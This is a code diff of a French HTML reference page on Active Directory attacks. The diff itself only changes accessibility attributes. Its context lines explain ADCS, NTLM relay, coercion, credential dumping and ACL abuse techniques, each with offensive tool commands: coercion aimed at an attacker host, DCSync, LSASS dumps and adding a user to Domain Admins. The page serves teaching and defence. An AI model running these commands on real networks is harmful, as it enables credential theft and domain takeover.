@@ -834,7 +665,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>certipy account update -u utilisateur -p mdp -user pc01 -upn administrateur</code></div>
       <div class="ad-point"><code>certipy req</code> puis <code>certipy auth -pfx</code> comme en ESC1</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-esc10" aria-labelledby="ad-t-esc10" data-panneau="esc10">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc10" aria-label="ESC10" data-panneau="esc10">
       <h2>ESC10</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Même scenario qu&rsquo;ESC9, mais la faiblesse est dans les réglages du contrôleur de domaine, pas dans le modèle. Un DC qui accepte la correspondance par UPN — en Kerberos ou en Schannel — se fie au nom plutôt qu&rsquo;au SID.</div>
@@ -855,7 +686,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>certipy find -stdout</code> affiche les deux réglages</div>
       <div class="ad-point"><code>PassTheCert</code> / Schannel pour la variante LDAPS</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-esc16" aria-labelledby="ad-t-esc16" data-panneau="esc16">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc16" aria-label="ESC16" data-panneau="esc16">
       <h2>ESC16</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">L&rsquo;extension de sécurité est désactivée au niveau de la CA : tous les certificats qu&rsquo;elle émet sortent sans SID, quel que soit le modèle. Combiné à une correspondance faible, même chemin qu&rsquo;ESC9 — mais cette fois aucun modèle n&rsquo;y échappe.</div>
@@ -875,7 +706,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point"><code>certipy req</code> puis <code>certipy auth -pfx</code> — identique à ESC9</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-certifried" aria-labelledby="ad-t-certifried" data-panneau="certifried">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-certifried" aria-label="Certifried" data-panneau="certifried">
       <h2>Certifried</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un compte machine peut modifier son propre <code>dNSHostName</code>. On le remplace par le nom d&rsquo;un contrôleur de domaine, on demande un certificat du modèle « Machine » : le SAN sort de l&rsquo;attribut, et le certificat authentifie… le DC.</div>
@@ -896,7 +727,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>certipy account update -u utilisateur -p mdp -user pc01 -dns dc01.domaine.lab</code></div>
       <div class="ad-point"><code>certipy req -ca REDFISH-CA -template Machine</code> puis <code>certipy auth -pfx</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-shadow-credentials" aria-labelledby="ad-t-shadow-credentials" data-panneau="shadow-credentials">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-shadow-credentials" aria-label="Shadow Credentials" data-panneau="shadow-credentials">
       <h2>Shadow Credentials</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">On écrit dans <code>msDS-KeyCredentialLink</code> d&rsquo;un compte notre propre clé publique. Le KDC accepte alors d&rsquo;authentifier ce compte par PKINIT avec notre clé privée : son TGT, sans jamais toucher à son mot de passe.</div>
@@ -918,7 +749,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>certipy shadow auto -username utilisateur -password mdp -account cible</code></div>
       <div class="ad-point"><code>Whisker.exe add /target:cible</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-esc17" aria-labelledby="ad-t-esc17" data-panneau="esc17">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-esc17" aria-label="ESC17" data-panneau="esc17">
       <h2>ESC17</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">ESC17 n&rsquo;attaque pas Kerberos mais les <strong>clients</strong> : avec un certificat serveur obtenu à tort pour le FQDN d&rsquo;un service légitime — WSUS, GLPI — on se fait passer pour ce service, et les agents installent ce qu&rsquo;on leur sert. Exécution de code en SYSTEM, sans toucher au DC.</div>
@@ -941,7 +772,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>GLPwnIou</code> — variante GLPI</div>
       <div class="ad-point"><code>certipy req -ca REDFISH-CA -template ServeurWeb -upn wsus.domaine.lab</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-petitpotam" aria-labelledby="ad-t-petitpotam" data-panneau="petitpotam">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-petitpotam" aria-label="PetitPotam" data-panneau="petitpotam">
       <h2>PetitPotam</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un appel EFSRPC — avant le correctif, sans même s&rsquo;identifier — fait ouvrir à la cible un chemin UNC de notre choix. Pour l&rsquo;ouvrir, elle s&rsquo;authentifie chez nous : son NTLM part dans notre filet.</div>
@@ -961,7 +792,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>python3 PetitPotam.py -d domaine.lab -u utilisateur -p motdepasse hote-attaquant dc01.domaine.lab</code></div>
       <div class="ad-point"><code>coercer</code> regroupe toutes les variantes de coercition.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-printerbug" aria-labelledby="ad-t-printerbug" data-panneau="printerbug">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-printerbug" aria-label="PrinterBug" data-panneau="printerbug">
       <h2>PrinterBug</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Le service Spooler d&rsquo;un serveur accepte qu&rsquo;on lui demande de prévenir un hôte à chaque changement de file d&rsquo;impression. Pour prévenir, il s&rsquo;authentifie chez cet hôte — avec le compte machine, même depuis un contrôleur de domaine.</div>
@@ -981,7 +812,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>python3 printerbug.py domaine.lab/utilisateur:motdepasse dc01.domaine.lab hote-attaquant</code></div>
       <div class="ad-point"><code>SpoolSample.exe</code> côté Windows.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-dfscoerce-shadowcoerce" aria-labelledby="ad-t-dfscoerce-shadowcoerce" data-panneau="dfscoerce-shadowcoerce">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-dfscoerce-shadowcoerce" aria-label="DFSCoerce &amp; ShadowCoerce" data-panneau="dfscoerce-shadowcoerce">
       <h2>DFSCoerce &amp; ShadowCoerce</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Deux autres façons d&rsquo;obtenir le même résultat qu&rsquo;un PrinterBug : un appel MS-DFSNM (espaces de noms DFS) ou FSSRPC (clichés instantanés) dont un paramètre est un chemin UNC contrôlé par l&rsquo;attaquant.</div>
@@ -1001,7 +832,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>dfscoerce.py</code>, <code>ShadowCoerce.py</code></div>
       <div class="ad-point"><code>coercer</code> — tous les canaux en un outil</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-privexchange" aria-labelledby="ad-t-privexchange" data-panneau="privexchange">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-privexchange" aria-label="PrivExchange" data-panneau="privexchange">
       <h2>PrivExchange</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Exchange permet à un utilisateur de s&rsquo;abonner à des notifications « push » vers une URL de son choix. Le serveur Exchange va frapper cette URL et s&rsquo;y authentifier, régulièrement, avec son compte machine — Tier 0.</div>
@@ -1021,7 +852,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>privexchange.py -h exchange.domaine.lab -d domaine.lab -u utilisateur -ah hôte-attaquant</code></div>
       <div class="ad-point"><code>ntlmrelayx.py -t ldap://dc.domaine.lab --escalate-user utilisateur</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-relais-ldap-rbcd" aria-labelledby="ad-t-relais-ldap-rbcd" data-panneau="relais-ldap-rbcd">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-relais-ldap-rbcd" aria-label="Relais NTLM vers LDAP" data-panneau="relais-ldap-rbcd">
       <h2>Relais NTLM vers LDAP</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Pas besoin de casser un hash : on le fait passer ailleurs. On force une machine à s&rsquo;authentifier chez nous, et on relaie sa négociation NTLM telle quelle vers le LDAP du contrôleur de domaine. La session qui s&rsquo;ouvre est la sienne — et une machine a le droit d&rsquo;écrire son propre objet.</div>
@@ -1044,7 +875,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>ntlmrelayx.py -t ldap://dc.domaine.lab --delegate-access --no-dump</code>.</div>
       <div class="ad-point">Côté coercition : <code>PetitPotam.py -d domaine.lab -u user -p mdp attacker.domaine.lab dc.domaine.lab</code>, ou <code>printerbug.py</code>.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-webdav-webclient" aria-labelledby="ad-t-webdav-webclient" data-panneau="webdav-webclient">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-webdav-webclient" aria-label="WebDAV &amp; WebClient" data-panneau="webdav-webclient">
       <h2>WebDAV &amp; WebClient</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Plutôt que de faire s&rsquo;authentifier la victime en SMB — souvent signé — on lui fait ouvrir un chemin HTTP : son service WebClient parle WebDAV avec notre serveur. Même relais, mais en HTTP, avec des signatures rarement exigées.</div>
@@ -1065,7 +896,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>ntlmrelayx.py</code> sert le WebDAV et relaie</div>
       <div class="ad-point"><code>PetitPotam.py -pipe</code> — variante via named pipe</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-cve-2025-33073" aria-labelledby="ad-t-cve-2025-33073" data-panneau="cve-2025-33073">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-cve-2025-33073" aria-label="CVE-2025-33073" data-panneau="cve-2025-33073">
       <h2>CVE-2025-33073</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Une réflexion NTLM qui bat la signature SMB. La négociation est trompée par un identifiant de cible ajouté au SPN : une session signée est acceptée alors qu&rsquo;elle est relayée vers le SMB de la machine elle-même. SYSTEM, sans même un relais vers un autre hôte.</div>
@@ -1086,7 +917,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>ntlmrelayx</code> adapté à la réflexion — PoC publics de juin 2025, à citer vérifiés</div>
       <div class="ad-point">Sources : Praetorian (« one-hop problem »), Synacktiv, Depth Security</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-drop-the-mic" aria-labelledby="ad-t-drop-the-mic" data-panneau="drop-the-mic">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-drop-the-mic" aria-label="Drop the MIC" data-panneau="drop-the-mic">
       <h2>Drop the MIC</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Le message AUTHENTICATE de NTLM porte un code d&rsquo;intégrité (MIC). En le retirant et en rétrogradant les drapeaux de la négociation, on relaye une session vers un serveur qui croit traiter un client sans MIC. Corrigé depuis 2019 : une fiche pour comprendre.</div>
@@ -1105,7 +936,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point"><code>ntlmrelayx.py --remove-mic</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-relais-exchange" aria-labelledby="ad-t-relais-exchange" data-panneau="relais-exchange">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-relais-exchange" aria-label="Relais NTLM vers Exchange" data-panneau="relais-exchange">
       <h2>Relais NTLM vers Exchange</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Exchange accepte NTLM sur ses services web (EWS, autodiscover, PowerShell). Une authentification relayée donne un accès à la boîte de la victime — ou à la console d&rsquo;administration si l&rsquo;on relaie un admin.</div>
@@ -1121,7 +952,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point"><code>ntlmrelayx.py -t https://exchange.domaine.lab/EWS/Exchange.asmx --no-smb-server</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-empoisonnement-llmnr" aria-labelledby="ad-t-empoisonnement-llmnr" data-panneau="empoisonnement-llmnr">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-empoisonnement-llmnr" aria-label="LLMNR, NBT-NS &amp; mDNS" data-panneau="empoisonnement-llmnr">
       <h2>LLMNR, NBT-NS &amp; mDNS</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Quand un nom ne se résout pas par DNS, Windows demande au voisinage : LLMNR, NBT-NS, mDNS. On répond « c&rsquo;est moi » à la place du vrai serveur, et le poste s&rsquo;authentifie chez nous de lui-même.</div>
@@ -1141,7 +972,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>responder -I eth0</code> — récolte les NetNTLMv2 ; <code>-wd</code> sert en plus un WPAD.</div>
       <div class="ad-point"><code>inveigh</code> côté Windows.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-mitm6" aria-labelledby="ad-t-mitm6" data-panneau="mitm6">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-mitm6" aria-label="mitm6" data-panneau="mitm6">
       <h2>mitm6</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Windows préfère IPv6 pour le DNS dès qu&rsquo;un routeur l&rsquo;annonce. On annonce le nôtre en DHCPv6 : le poste nous prend pour serveur DNS, on ne répond qu&rsquo;au nom « wpad », et son authentification NTLM finit dans notre filet.</div>
@@ -1161,7 +992,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>mitm6 -d domaine.lab</code></div>
       <div class="ad-point"><code>ntlmrelayx.py -6 -t ldaps://dc01.domaine.lab -wh wpad.domaine.lab</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-adidns" aria-labelledby="ad-t-adidns" data-panneau="adidns">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-adidns" aria-label="ADIDNS" data-panneau="adidns">
       <h2>ADIDNS</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Le DNS d&rsquo;un domaine Active Directory est… Active Directory. Tout utilisateur authentifié peut y créer des enregistrements. On y inscrit le nôtre pour un nom que les postes cherchent, et ils viennent s&rsquo;authentifier chez nous — sans aucun empoisonnement sur le réseau.</div>
@@ -1182,7 +1013,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>dnstool.py -u domaine\utilisateur -p mdp --record '*' --action add --data hôte-attaquant dc01.domaine.lab -r</code></div>
       <div class="ad-point">PowerMad pour les variantes</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-wpad" aria-labelledby="ad-t-wpad" data-panneau="wpad">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-wpad" aria-label="WPAD" data-panneau="wpad">
       <h2>WPAD</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un poste cherche automatiquement un fichier <code>wpad.dat</code> pour configurer son proxy. Si l&rsquo;on répond à sa place, tout son trafic HTTP passe par nous — et la première réponse 401 lui fait envoyer son NTLM.</div>
@@ -1202,7 +1033,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>responder -I eth0 -wd</code> — sert le WPAD en plus du poison</div>
       <div class="ad-point">mitm6 pour la variante DHCPv6</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-dcsync" aria-labelledby="ad-t-dcsync" data-panneau="dcsync">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-dcsync" aria-label="DCSync" data-panneau="dcsync">
       <h2>DCSync</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">On se fait passer pour un contrôleur de domaine auprès d&rsquo;un vrai, et on lui demande de nous répliquer les mots de passe du domaine. Il envoie les hashes de tous les comptes — <code>krbtgt</code> compris — sans rien écrire dans l&rsquo;annuaire.</div>
@@ -1223,7 +1054,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">Impacket <strong>secretsdump</strong> avec l&rsquo;option <code>-just-dc</code> : on passe le compte, son mot de passe ou son hash, et l&rsquo;adresse du DC.</div>
       <div class="ad-point">mimikatz <code>lsadump::dcsync /domain:domaine.lab /user:krbtgt</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-ntdsdit" aria-labelledby="ad-t-ntdsdit" data-panneau="ntdsdit">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-ntdsdit" aria-label="Extraction de ntds.dit" data-panneau="ntdsdit">
       <h2>Extraction de ntds.dit</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Avec un accès administrateur à un contrôleur de domaine — ou à sa sauvegarde — on copie la base <code>ntds.dit</code> et la ruche <code>SYSTEM</code>, puis on extrait tous les hashes hors ligne. Le DC ne voit passer qu&rsquo;une copie de fichier.</div>
@@ -1244,7 +1075,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>ntdsutil &quot;ac i ntds&quot; &quot;ifm&quot; &quot;create full&quot; q q</code></div>
       <div class="ad-point"><code>impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-gpp-cpassword" aria-labelledby="ad-t-gpp-cpassword" data-panneau="gpp-cpassword">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-gpp-cpassword" aria-label="GPP cpassword" data-panneau="gpp-cpassword">
       <h2>GPP cpassword</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Avant 2014, les préférences de stratégie de groupe permettaient de définir un mot de passe (compte local, tâche planifiée). Il était stocké dans SYSVOL, chiffré avec une clé AES publiée par Microsoft. Tout le domaine peut le lire — et le déchiffrer.</div>
@@ -1264,7 +1095,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">PowerSploit <strong>Get-GPPPassword</strong></div>
       <div class="ad-point"><code>gpp-decrypt &lt;valeur-cpassword&gt;</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-laps" aria-labelledby="ad-t-laps" data-panneau="laps">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-laps" aria-label="LAPS" data-panneau="laps">
       <h2>LAPS</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">LAPS stocke le mot de passe de l&rsquo;administrateur local de chaque machine… dans un attribut de l&rsquo;annuaire. Quiconque peut lire cet attribut devient administrateur local sur tous les postes concernés — et tout se joue dans les droits LDAP.</div>
@@ -1285,7 +1116,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><strong>LAPSToolkit</strong> : <code>Find-LAPSDelegatedGroups</code>, <code>Get-LAPSComputers</code></div>
       <div class="ad-point">PowerView <code>Get-DomainObject -Identity poste01 -Properties ms-Mcs-AdmPwd</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-gmsa" aria-labelledby="ad-t-gmsa" data-panneau="gmsa">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-gmsa" aria-label="gMSA" data-panneau="gmsa">
       <h2>gMSA</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un compte de service géré (gMSA) a un mot de passe géré par le contrôleur de domaine. Les comptes autorisés peuvent le lire. Avec un droit d&rsquo;écriture sur le gMSA, on s&rsquo;ajoute à la liste — puis on le lit.</div>
@@ -1306,7 +1137,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>gMSADumper.py -d domaine.lab -u utilisateur -p motdepasse -l dc01.domaine.lab</code></div>
       <div class="ad-point">PowerView <code>Get-DomainGMSA</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-lsass" aria-labelledby="ad-t-lsass" data-panneau="lsass">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-lsass" aria-label="Dump de LSASS" data-panneau="lsass">
       <h2>Dump de LSASS</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Le processus LSASS détient les secrets des sessions de la machine : hashes NTLM, tickets Kerberos, parfois mots de passe en clair. Administrateur du poste, on les lui extirpe — et tout ce qui s&rsquo;est connecté ici devient à nous.</div>
@@ -1328,7 +1159,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>procdump -ma lsass.exe lsass.dmp</code> puis <code>pypykatz lsa minidump lsass.dmp</code></div>
       <div class="ad-point"><code>rundll32 comsvcs.dll, MiniDump &lt;pid&gt; dump.dmp full</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-token-impersonation" aria-labelledby="ad-t-token-impersonation" data-panneau="token-impersonation">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-token-impersonation" aria-label="Impersonation de token" data-panneau="token-impersonation">
       <h2>Impersonation de token</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Sur une machine, chaque session porte un jeton d&rsquo;accès. Avec <code>SeImpersonatePrivilege</code> — typique des comptes de service — un processus peut emprunter le jeton d&rsquo;un autre : celui d&rsquo;un administrateur connecté, par exemple.</div>
@@ -1349,7 +1180,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">Incognito (Metasploit), mimikatz <code>token::elevate</code></div>
       <div class="ad-point">SharpImpersonation</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-ticket-export" aria-labelledby="ad-t-ticket-export" data-panneau="ticket-export">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-ticket-export" aria-label="Export de tickets Kerberos" data-panneau="ticket-export">
       <h2>Export de tickets Kerberos</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Les tickets Kerberos des sessions d&rsquo;une machine sont en mémoire. On les exporte en fichiers, on les injecte ailleurs, et on les utilise tels quels : plus besoin du mot de passe jusqu&rsquo;à leur expiration.</div>
@@ -1370,7 +1201,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">mimikatz <code>kerberos::list /export</code></div>
       <div class="ad-point"><code>ticket_converter</code> pour convertir <code>.kirbi</code> en <code>.ccache</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-password-spraying" aria-labelledby="ad-t-password-spraying" data-panneau="password-spraying">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-password-spraying" aria-label="Password spraying" data-panneau="password-spraying">
       <h2>Password spraying</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un seul mot de passe, essayé sur des centaines de comptes. On reste sous le seuil de verrouillage de chacun — et au bout du compte, quelques portes s&rsquo;ouvrent.</div>
@@ -1391,7 +1222,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>DomainPasswordSpray.ps1</code></div>
       <div class="ad-point"><code>spray.sh</code> — gère les délais anti-verrouillage</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-genericall-groupe" aria-labelledby="ad-t-genericall-groupe" data-panneau="genericall-groupe">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-genericall-groupe" aria-label="GenericAll sur un groupe" data-panneau="genericall-groupe">
       <h2>GenericAll sur un groupe</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte"><code>GenericAll</code> sur un groupe, c&rsquo;est le contrôle total de son objet. Le plus simple des abus : on s&rsquo;y ajoute soi-même. Sur <code>Domain Admins</code>, c&rsquo;est terminé.</div>
@@ -1412,7 +1243,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>net group &quot;Domain Admins&quot; utilisateur /add /domain</code></div>
       <div class="ad-point">PowerView <code>Add-DomainGroupMember -Identity &quot;Domain Admins&quot; -Members utilisateur</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-droits-ordinateur" aria-labelledby="ad-t-droits-ordinateur" data-panneau="droits-ordinateur">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-droits-ordinateur" aria-label="Droits d&#39;écriture sur un ordinateur" data-panneau="droits-ordinateur">
       <h2>Droits d&#39;écriture sur un ordinateur</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un droit d&rsquo;écriture sur un compte machine ouvre plusieurs portes : y écrire un RBCD, lui ajouter une clé (Shadow Credentials), lire son LAPS si le droit le permet. Toutes mènent à la machine — et l&rsquo;attaquant choisit sa préférée.</div>
@@ -1434,7 +1265,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>pywhisker</code> — écriture de Shadow Credentials</div>
       <div class="ad-point">BloodHound pour repérer les droits</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-writeowner-writedacl" aria-labelledby="ad-t-writeowner-writedacl" data-panneau="writeowner-writedacl">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-writeowner-writedacl" aria-label="WriteOwner puis WriteDACL" data-panneau="writeowner-writedacl">
       <h2>WriteOwner puis WriteDACL</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Pouvoir changer le propriétaire d&rsquo;un objet suffit à tout : le propriétaire peut réécrire la liste de droits, et une fois <code>GenericAll</code> accordé à soi-même, on fait ce qu&rsquo;on veut de l&rsquo;objet. Deux droits modestes, enchaînés, valent un contrôle total.</div>
@@ -1455,7 +1286,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">PowerView <code>Set-DomainObjectOwner</code> puis <code>Add-DomainObjectAcl -Rights All</code></div>
       <div class="ad-point"><code>impacket-owner.py</code> et <code>impacket-dacledit.py</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-genericall-utilisateur" aria-labelledby="ad-t-genericall-utilisateur" data-panneau="genericall-utilisateur">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-genericall-utilisateur" aria-label="GenericAll sur un utilisateur" data-panneau="genericall-utilisateur">
       <h2>GenericAll sur un utilisateur</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte"><code>GenericAll</code> sur un compte utilisateur ouvre plusieurs chemins : réinitialiser son mot de passe, lui ajouter une clé (Shadow Credentials), lui poser un SPN pour le « roaster », ou lui imposer un script d&rsquo;ouverture de session. On choisit selon le bruit acceptable.</div>
@@ -1476,7 +1307,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">PowerView <code>Set-DomainUserPassword</code> (LDAPS), <code>Set-DomainObject</code></div>
       <div class="ad-point"><code>pywhisker</code>, <code>targetedKerberoast</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-exchange-windows-permissions" aria-labelledby="ad-t-exchange-windows-permissions" data-panneau="exchange-windows-permissions">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-exchange-windows-permissions" aria-label="Exchange Windows Permissions" data-panneau="exchange-windows-permissions">
       <h2>Exchange Windows Permissions</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Installer Exchange crée des groupes aux droits énormes sur le domaine. <code>Exchange Windows Permissions</code> peut réécrire la liste de droits du domaine : on s&rsquo;y ajoute, on s&rsquo;accorde DCSync, on s&rsquo;en va — et Exchange reste Tier 0 pour toujours.</div>
@@ -1497,7 +1328,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">PowerView <code>Add-DomainObjectAcl -TargetDomain -PrincipalIdentity utilisateur -Rights DCSync</code></div>
       <div class="ad-point"><code>ntlmrelayx.py --escalate-user utilisateur</code> — accorde les droits DCSync après un relais</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-badsuccessor" aria-labelledby="ad-t-badsuccessor" data-panneau="badsuccessor">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-badsuccessor" aria-label="BadSuccessor" data-panneau="badsuccessor">
       <h2>BadSuccessor</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Windows Server 2025 introduit les comptes de service managés délégués (dMSA) et un attribut qui désigne le compte « précédent » lors d&rsquo;une migration. On crée un dMSA « précédé » par l&rsquo;administrateur du domaine : le KDC rend ses clés. Un droit sur une OU suffit.</div>
@@ -1520,7 +1351,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>impacket-getST -dmsa</code> (branche master)</div>
       <div class="ad-point"><code>SharpSuccessor</code> (Akamai) — création du dMSA et du lien</div>
     </article>
